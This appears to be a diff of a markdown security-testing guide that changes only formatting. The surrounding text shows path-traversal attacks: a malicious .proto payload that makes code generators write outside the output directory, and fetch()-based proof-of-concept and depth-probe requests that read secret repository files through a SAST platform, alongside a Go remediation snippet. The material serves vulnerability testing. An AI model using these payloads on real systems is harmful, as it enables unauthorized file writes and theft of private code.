@@ -51,6 +51,7 @@ if strings.HasSuffix(filename, ".proto") {
 ```
 
 **Malicious .proto payload:**
+
 ```protobuf
 syntax = "proto3";
 package exploit;
@@ -67,13 +68,14 @@ Run tool with `-output ./safe_output` → file written to `/tmp/pwned/evil.proto
 **Generalized testing pattern:**
 
 | Tool Category | Metadata Field | Risk |
-|---|---|---|
+| --- | --- | --- |
 | Protobuf code generators | `go_package`, `java_package`, `csharp_namespace` | Output path |
 | Thrift compilers | `namespace` directive | Output dir |
 | OpenAPI generators | `x-filepath`, tag names, server URL | Output path |
 | GraphQL codegen | schema directives, type names | Output path |
 
 **Remediation:**
+
 ```go
 absOutput, _ := filepath.Abs(outputDir)
 absFinal, _ := filepath.Abs(finalPath)
@@ -94,6 +96,7 @@ POST /org/[ORG_ID]/project/[PROJECT_ID]/sast-issues/[ISSUE_ID]/file
 ```
 
 `path` incorporated into GitHub raw URL without sanitization:
+
 ```
 # Intended: https://raw.githubusercontent.com/{user}/{imported-repo}/{branch}/{path}
 # With traversal "../../secret-repo/main/secret.txt":
@@ -101,6 +104,7 @@ POST /org/[ORG_ID]/project/[PROJECT_ID]/sast-issues/[ISSUE_ID]/file
 ```
 
 **PoC:**
+
 ```javascript
 let res = await fetch("<sast-platform-host>/org/[ORG_ID]/project/[PROJECT_ID]/sast-issues/[ISSUE_ID]/file", {
     method: "POST",
@@ -111,6 +115,7 @@ let res = await fetch("<sast-platform-host>/org/[ORG_ID]/project/[PROJECT_ID]/sa
 ```
 
 **Depth probe:**
+
 ```javascript
 let depthCheck = await fetch("<endpoint>", {
     method: "POST",
@@ -125,6 +130,7 @@ let depthCheck = await fetch("<endpoint>", {
 ## Validation
 
 **V1:**
+
 ```bash
 echo "original" > /tmp/pwned/canary.proto
 ./protodump -binary malicious_binary -output ./safe_output
